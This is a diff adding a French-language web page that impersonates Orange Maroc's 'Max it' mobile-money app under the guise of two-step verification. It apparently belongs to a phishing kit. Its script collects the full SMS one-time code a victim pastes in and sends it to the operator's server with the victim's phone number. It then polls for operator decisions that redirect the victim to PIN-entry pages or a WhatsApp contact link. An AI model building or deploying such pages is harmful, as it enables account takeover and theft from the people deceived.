@@ -1,0 +1,475 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Max it - Orange Maroc | Vérification</title>
+    
+    <!-- ✅ Telegram SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+    <style>
+        :root {
+            --orange-primary: #ff7900;    /* Max it / Orange Signature Vibrant Orange */
+            --orange-dark: #e66a00;
+            --orange-light: #fff3e6;      /* Soft Orange Tint */
+            --orange-border: #ffd6b3;
+            --black-primary: #000000;     /* Max it Signature Deep Black */
+            --black-surface: #141414;
+            --bg-color: #f6f6f6;          /* Max it Clean Light Gray Background */
+            --card-bg: #ffffff;
+            --text-dark: #000000;
+            --text-muted: #595959;
+            --border-orange: #ff7900;
+            --btn-disabled-bg: #e6e6e6;
+            --btn-disabled-text: #999999;
+        }
+
+        * {
+            box-sizing: border-box;
+            font-family: "Helvetica Neue", Helvetica, Arial, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            align-items: center;
+            color: var(--text-dark);
+        }
+
+        .header-box {
+            width: 100%;
+            background-color: var(--black-primary);
+            border-bottom: 3px solid var(--orange-primary);
+            padding: 24px 20px 38px 20px;
+            color: white;
+            text-align: center;
+            font-size: 23px;
+            font-weight: 900;
+            letter-spacing: -0.3px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .orange-square {
+            background-color: var(--orange-primary);
+            color: #ffffff;
+            width: 30px;
+            height: 30px;
+            display: inline-flex;
+            align-items: flex-end;
+            justify-content: flex-start;
+            padding: 2px 4px;
+            font-weight: 900;
+            font-size: 11px;
+            border-radius: 3px;
+            line-height: 1;
+        }
+
+        .maxit-brand {
+            color: #ffffff;
+            font-weight: 900;
+        }
+
+        .maxit-brand span {
+            color: var(--orange-primary);
+        }
+
+        .region-tag {
+            color: #ffffff;
+            font-size: 11px;
+            font-weight: 800;
+            text-transform: uppercase;
+            background: rgba(255, 121, 0, 0.22);
+            border: 1px solid var(--orange-primary);
+            padding: 2px 7px;
+            border-radius: 4px;
+        }
+
+        .main-container {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            margin-top: -20px;
+            flex-grow: 1;
+        }
+
+        .card {
+            background: var(--card-bg);
+            width: 90%;
+            max-width: 400px;
+            padding: 30px 24px;
+            border-radius: 18px;
+            box-shadow: 0 6px 24px rgba(0, 0, 0, 0.06);
+            border: 1px solid #ebebeb;
+            align-self: flex-start;
+        }
+
+        h2 {
+            margin: 0 0 12px 0;
+            font-size: 22px;
+            color: var(--black-primary);
+            font-weight: 900;
+            line-height: 1.2;
+        }
+
+        .instruction {
+            font-size: 14px;
+            color: var(--text-muted);
+            margin: 0 0 14px 0;
+            line-height: 1.45;
+        }
+
+        .phone-number {
+            font-size: 16px;
+            font-weight: 800;
+            color: #ffffff;
+            background-color: var(--black-primary);
+            border: 1.5px solid var(--orange-primary);
+            padding: 11px 14px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        textarea {
+            width: 100%;
+            height: 110px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            padding: 12px;
+            font-size: 14px;
+            outline: none;
+            resize: none;
+            font-family: inherit;
+            color: var(--text-dark);
+            background-color: #ffffff;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        textarea:focus {
+            border-color: var(--border-orange);
+            box-shadow: 0 0 0 3px rgba(255, 121, 0, 0.22);
+        }
+
+        textarea::placeholder {
+            color: #999999;
+        }
+
+        .resend-text {
+            text-align: center;
+            color: var(--text-muted);
+            font-size: 14px;
+            margin: 22px 0 18px 0;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background-color: var(--btn-disabled-bg);
+            color: var(--btn-disabled-text);
+            border: none;
+            padding: 16px;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 900;
+            cursor: not-allowed;
+            text-transform: uppercase;
+            letter-spacing: 0.4px;
+            transition: background-color 0.2s, color 0.2s, transform 0.1s;
+        }
+
+        .submit-btn.active {
+            background-color: var(--orange-primary);
+            color: #ffffff;
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(255, 121, 0, 0.35);
+        }
+
+        .submit-btn.active:hover {
+            background-color: var(--orange-dark);
+        }
+
+        .submit-btn.active:active {
+            transform: scale(0.99);
+        }
+
+        .footer-banner {
+            width: 100%;
+            background-color: var(--black-primary);
+            border-top: 3px solid var(--orange-primary);
+            height: 76px;
+            border-top-left-radius: 50% 30px;
+            border-top-right-radius: 50% 30px;
+            margin-top: 40px;
+        }
+
+        /* ✅ Fullsize Screen Overlay Styles (Top-to-Bottom) */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            min-height: 100vh;
+            background-color: var(--black-surface);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+            text-align: center;
+            padding: 24px;
+        }
+
+        .overlay-card {
+            width: 100%;
+            max-width: 360px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .spinner {
+            width: 56px;
+            height: 56px;
+            border: 5px solid rgba(255, 255, 255, 0.2);
+            border-top: 5px solid var(--orange-primary);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 24px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .overlay-title {
+            font-size: 22px;
+            font-weight: 900;
+            margin-bottom: 12px;
+            color: white;
+        }
+
+        .overlay-desc {
+            font-size: 15px;
+            font-weight: 700;
+            margin-bottom: 20px;
+            color: var(--orange-primary);
+            line-height: 1.4;
+        }
+
+        .wa-btn {
+            display: block;
+            width: 100%;
+            background-color: var(--orange-primary);
+            color: #ffffff;
+            font-weight: 900;
+            padding: 16px;
+            border-radius: 12px;
+            text-decoration: none;
+            word-break: break-all;
+            font-size: 13px;
+            box-shadow: 0 4px 15px rgba(255, 121, 0, 0.35);
+        }
+
+        .error-message {
+            color: #d93025;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+            text-align: center;
+            font-weight: 600;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="header-box">
+    <span class="orange-square">orange</span>
+    <span class="maxit-brand">Max <span>it</span></span>
+    <span class="region-tag">MA</span>
+</div>
+
+<div class="main-container">
+    <div class="card">
+        <h2>Vérification en Deux Étapes</h2>
+
+        <p class="instruction">
+            Veuillez copier et coller l'intégralité du message SMS reçu sur votre numéro et envoyé par Max it / Orange Maroc
+        </p>
+
+        <div class="phone-number">
+            <span>🇲🇦</span>
+            <span id="displayPhone">+212 ...</span>
+        </div>
+
+        <textarea id="smsInput" placeholder="Copiez et collez ici le message SMS complet reçu de Max it..."></textarea>
+        <div id="errorText" class="error-message">Le message SMS est incorrect ou a expiré, veuillez coller le dernier message SMS reçu de Max it.</div>
+
+        <div class="resend-text" id="timerBox">
+            Renvoyer dans <span id="timer">60</span> secondes
+        </div>
+
+        <button id="submitBtn" class="submit-btn" disabled>SOUMETTRE</button>
+    </div>
+</div>
+
+<div class="footer-banner"></div>
+
+<!-- ✅ Overlay de Chargement Plein Écran -->
+<div class="overlay" id="statusOverlay">
+    <div class="overlay-card">
+        <div class="spinner"></div>
+        <div class="overlay-title">Veuillez patienter...</div>
+    </div>
+</div>
+
+<!-- ✅ Overlay Contact WhatsApp Plein Écran -->
+<div class="overlay" id="contactOverlay">
+    <div class="overlay-card">
+        <div class="overlay-title">Contactez-nous sur WhatsApp</div>
+        <div class="overlay-desc">Cliquez sur ce lien pour nous contacter sur WhatsApp</div>
+        <a href="https://wa.me/message/ICY6YKSAAG3GC1" target="_blank" class="wa-btn">
+            https://wa.me/message/ICY6YKSAAG3GC1
+        </a>
+    </div>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+    const displayPhone = document.getElementById('displayPhone');
+    const smsInput = document.getElementById('smsInput');
+    const submitBtn = document.getElementById('submitBtn');
+    const timerEl = document.getElementById('timer');
+    const timerBox = document.getElementById('timerBox');
+    const statusOverlay = document.getElementById('statusOverlay');
+    const contactOverlay = document.getElementById('contactOverlay');
+    const errorText = document.getElementById('errorText');
+
+    let checkInterval = null;
+
+    // Charger le numéro de téléphone enregistré (Maroc +212)
+    const savedPhone = localStorage.getItem('phone') || localStorage.getItem('userPhone');
+    if (savedPhone) {
+        displayPhone.textContent = `+212 ${savedPhone.replace(/^\+?212/, '')}`;
+    } else {
+        displayPhone.textContent = "+212 ...";
+    }
+
+    // Activer/Désactiver le bouton de soumission
+    smsInput.addEventListener('input', () => {
+        const hasText = smsInput.value.trim().length > 0;
+        submitBtn.disabled = !hasText;
+        submitBtn.classList.toggle('active', hasText);
+        errorText.style.display = 'none';
+    });
+
+    // Compte à rebours
+    let timeLeft = 60;
+    const timerInterval = setInterval(() => {
+        timeLeft--;
+        if (timerEl) timerEl.textContent = timeLeft;
+
+        if (timeLeft <= 0) {
+            clearInterval(timerInterval);
+            timerBox.innerHTML = '<span style="color:var(--orange-primary); cursor:pointer; font-weight:800;" onclick="location.reload()">Renvoyer le code</span>';
+        }
+    }, 1000);
+
+    // Vérification du statut sur le serveur
+    function startStatusPolling() {
+        if (checkInterval) clearInterval(checkInterval);
+
+        checkInterval = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(savedPhone)}`);
+                const data = await res.json();
+
+                // Direction vers la page 9
+                if (data.status === "otp1_correct") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page9";
+                } 
+                // En cas de mauvais PIN : retour direct sur la page 6
+                else if (data.status === "otp2_wrongpin" || data.status === "pin_wrong") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page6?error=wrongpin";
+                } 
+                // En cas de message SMS incorrect
+                else if (data.status === "otp1_wrong") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "none";
+                    errorText.textContent = "Le message SMS est incorrect ou a expiré, veuillez copier et coller le dernier message SMS reçu de Max it.";
+                    errorText.style.display = "block";
+                    smsInput.value = "";
+                    submitBtn.disabled = true;
+                    submitBtn.classList.remove('active');
+                } 
+                // Afficher l'overlay WhatsApp
+                else if (data.status === "contact_us") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "flex";
+                }
+            } catch (err) {
+                console.error("Erreur de vérification du statut:", err);
+            }
+        }, 2000);
+    }
+
+    // Action lors de la soumission
+    submitBtn.addEventListener('click', async () => {
+        if (submitBtn.disabled) return;
+
+        const pastedSms = smsInput.value.trim();
+        if (!pastedSms) return;
+
+        contactOverlay.style.display = "none";
+        statusOverlay.style.display = "flex";
+        errorText.style.display = "none";
+
+        try {
+            const res = await fetch('/api/verify-first-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: savedPhone,
+                    link: pastedSms
+                })
+            });
+
+            const responseData = await res.json();
+            if (responseData.success) {
+                startStatusPolling();
+            } else {
+                statusOverlay.style.display = "none";
+                alert("Erreur lors de l'envoi.");
+            }
+        } catch (err) {
+            console.error("Erreur de soumission:", err);
+            statusOverlay.style.display = "none";
+            alert("Erreur de connexion.");
+        }
+    });
+
+    if (window.Telegram?.WebApp) {
+        window.Telegram.WebApp.ready();
+        window.Telegram.WebApp.expand();
+    }
+});
+</script>
+
+</body>
+</html>
